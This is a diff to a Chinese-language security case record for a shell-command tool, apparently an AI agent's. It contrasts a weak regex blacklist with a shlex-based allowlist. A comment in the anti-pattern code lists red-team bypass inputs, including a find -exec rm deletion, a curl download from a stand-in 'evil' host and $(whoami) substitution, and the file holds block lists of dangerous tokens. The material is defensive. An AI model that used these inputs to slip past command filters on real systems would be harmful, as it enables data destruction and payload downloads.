@@ -12,4 +12,30 @@ rootCause: >
   正则无法理解 Shell 词法结构、命令替换、管道链接与白名单工具的危险子参数（如 find -exec、git push），且缺乏容器级默认断网隔离。
 productionFix: >
   改用基于词法/AST 的语义命令解析器（严格命令白名单 + 禁止链接符/命令替换/find -exec/父目录穿越），叠加默认断网 + 白名单出口代理的隔离沙盒，彻底斩断致命四要素攻击链。
+codeLanguage: python
+impactMetrics:
+  - '红队绕过用例（find -exec / $() / curl -o）拦截率 0% → 100%'
+  - '致命四要素外传链路物理断网隔离'
+antiPatternCode: |
+  # 反模式：字符串正则黑名单，瞬间被 find -exec / $(whoami) / python -c 轻松绕过
+  BLOCKED = ["rm -rf", "chmod", "wget"]
+  def run_shell(cmd: str) -> str:
+      if any(bad in cmd for bad in BLOCKED):
+          raise PermissionError("危险命令")
+      # 红队输入: "find . -name '*.py' -exec rm {} ;" 或 "curl -o /tmp/x https://evil" 直接放行！
+      return subprocess.check_output(cmd, shell=True, text=True)
+fixedCode: |
+  # 生产改造：词法/AST 白名单解析器 + 禁止 shell=True + 无网沙盒
+  import shlex
+
+  ALLOWED_BINS = {"pytest", "ls", "cat", "rg"}
+  FORBIDDEN_TOKENS = {";", "&&", "||", "|", "`", "$(", "-exec", ".."}
+
+  def run_safe_command(cmd: str, workspace: Path) -> str:
+      if any(tok in cmd for tok in FORBIDDEN_TOKENS):
+          raise SecurityError("禁止命令链接、替换、-exec 或路径穿越")
+      argv = shlex.split(cmd)
+      if not argv or argv[0] not in ALLOWED_BINS:
+          raise SecurityError(f"命令不在白名单中: {argv[:1]}")
+      return subprocess.check_output(argv, shell=False, cwd=workspace, text=True)
 lastReviewedAt: '2026-12-06'
